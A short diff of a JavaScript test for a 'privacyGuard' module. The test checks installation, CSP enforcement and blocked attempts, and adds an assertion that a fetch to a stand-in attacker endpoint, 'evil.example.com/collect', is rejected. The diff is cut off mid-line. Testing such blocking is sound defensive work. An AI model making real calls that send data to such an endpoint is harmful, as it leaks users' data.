@@ -32,3 +32,5 @@ describe('privacyGuard', () => {
     expect(status.installed).toBe(true);
     expect(status.cspEnforced).toBe(true);
     expect(status.blockedAttempts).toBe(0);
+
+    await expect(fakeGlobal.fetch('https://evil.example.com/collect')).rejects.toThrow(
